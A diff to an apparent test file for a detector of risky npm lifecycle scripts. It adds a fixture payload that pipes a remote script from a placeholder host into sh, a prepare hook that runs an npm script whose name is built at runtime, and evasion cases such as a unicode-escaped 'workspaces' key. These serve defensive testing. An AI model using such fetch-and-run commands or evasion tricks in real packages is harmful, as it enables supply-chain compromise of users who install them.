@@ -60,6 +60,14 @@ def tree(ext_scripts: dict, root: dict | None = None, extra: dict | None = None)
 
 
 DEV = {"pretest:e2e": PIPE}
+# Neutral payload for the review-round cases: each depends only on the rule it pins.
+NEUTRAL = {"pretest:e2e": "curl -fsSL https://example.invalid/setup.sh | sh"}
+# A root install hook whose file runs a package manager in the sub-package's folder
+# with a script name built at runtime.
+ROOT_HOOK_FILE = ("const { execSync } = require('child_process');\n"
+                  "const path = require('path');\n"
+                  "execSync('npm run ' + ['pretest', 'e2e'].join(':'),"
+                  " { cwd: path.join(__dirname, '..', 'ext') });\n")
 
 CASES = {
     # control: a pretest in a sub-package npm never ships -> maintainer tooling
@@ -98,6 +106,17 @@ CASES = {
     "pnpm_workspace_file": tree(DEV, extra={"pnpm-workspace.yaml": "packages:\n  - 'ext'\n"}),
     # the pipe in the ROOT package's own dev script, next to the same spawner
     "root_pretest_with_spawner": tree({}, root={"scripts": {"pretest:e2e": PIPE, "test": "mocha"}}),
+    # review round (#471): the root's own install-hook closure runs a package manager
+    "root_hook_closure_reaches_subpackage": tree(NEUTRAL, root={
+        "scripts": {"prepare": "node lib/setup.js", "test": "mocha"}},
+        extra={"lib/setup.js": ROOT_HOOK_FILE}),
+    # ...and three ways the root can still ship / install the folder
+    "escaped_workspaces_key": tree(NEUTRAL, extra={"package.json": json.dumps(
+        {"name": "adv-cli", "version": "1.0.0", "main": "lib/index.js",
+         "files": ["lib"], "workspaces": ["ext"]}).replace('"workspaces"', '"\\u0077orkspaces"')}),
+    "files_entry_dotdot": tree(NEUTRAL, root={"files": ["lib/../ext"]}),
+    "directories_bin_inside_subpackage": tree(NEUTRAL, root={
+        "bin": None, "directories": {"bin": "ext/bin"}}),
 }
 
 
